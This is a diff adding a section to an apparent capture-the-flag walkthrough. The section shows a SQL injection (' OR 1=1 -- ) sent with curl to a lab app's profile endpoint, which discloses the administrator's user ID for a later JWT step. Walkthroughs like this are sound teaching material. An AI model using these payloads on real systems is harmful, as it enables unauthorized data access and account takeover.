@@ -103,3 +103,41 @@ curl -sS -i -c /tmp/bobby.cookies -b /tmp/bobby.cookies \
 ```
 
 The login response set an `auth_token` cookie and redirected to `/chat`.
+
+## 3. SQL injection — disclose the administrator user ID
+
+The profile POST handler inserted the supplied `token` directly into a SQL expression. Sending the following value made the WHERE clause true for every row:
+
+```text
+' OR 1=1 -- 
+```
+
+Run:
+
+```bash
+curl -sS -b /tmp/bobby.cookies \
+  -X POST "$BASE/profile" \
+  --data-urlencode "token=' OR 1=1 -- " \
+  -o /tmp/bobby-profile.html
+
+grep -iE 'User ID:|Username:|Role:' /tmp/bobby-profile.html
+```
+
+The relevant row from the solved instance was:
+
+```text
+User ID: a9ed9e91-fe20-4b7f-bd45-9e37a6f05aee
+Username: bobby_1c024004e61620f44221
+Role: admin
+```
+
+There was also an account named `admin`, but its role was `chatter`. The privileged account was the randomly generated `bobby_...` account.
+
+Save the administrator ID for the JWT step:
+
+```bash
+export ADMIN_ID="a9ed9e91-fe20-4b7f-bd45-9e37a6f05aee"
+```
+
+> **Instance note:** The administrator username and UUID are generated at application startup. They may be different when a new challenge instance is launched. Re-run the SQL injection and use the ID returned by that instance.
+
